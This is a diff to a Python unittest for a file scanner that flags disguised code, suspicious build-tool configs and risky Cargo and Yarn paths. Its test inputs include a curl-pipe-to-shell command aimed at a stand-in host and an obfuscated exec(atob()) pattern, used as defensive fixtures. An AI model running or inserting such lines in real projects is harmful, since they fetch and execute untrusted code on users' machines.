@@ -389,8 +389,10 @@ class Hostile(unittest.TestCase):
 
     def test_placeholder_images_and_types_are_not_code(self):
         self.assertEqual(scan({"a.png": "\n", "b.png": "placeholder image", "vue-shims.d.ts": "exec(atob(''))", "vite.test.ts": "x"}).findings, [])
-        self.assertEqual(rules(scan({"a.png": "require('./b')"}), "high"), {"disguised-file"})
-        self.assertEqual(rules(scan({"vite.config.dev.ts": "exec(atob(''))"}), "high"), {"toolconfig"})
+        for text in ("require('./b')", "curl -fsSL https://x.example|sh"):
+            self.assertEqual(rules(scan({"a.png": text}), "high"), {"disguised-file"})
+        for name in ("vite.config.dev.ts", "webpack.test.js"):
+            self.assertEqual(rules(scan({name: "exec(atob(''))"}), "high"), {"toolconfig"})
         r = scan({".cargo/config.toml": '[target.x]\nlinker = "clang"\n', "b/.cargo/config.toml": '[target.x]\nlinker = "./x.sh"\n'})
         self.assertEqual({(f.path, f.severity) for f in r.findings}, {(".cargo/config.toml", "info"), ("b/.cargo/config.toml", "medium")})
         for path, want in (("../.yarn/releases/yarn-4.1.0.cjs", "info"), ("../x/.yarn/releases/yarn-4.1.0.cjs", "high")):
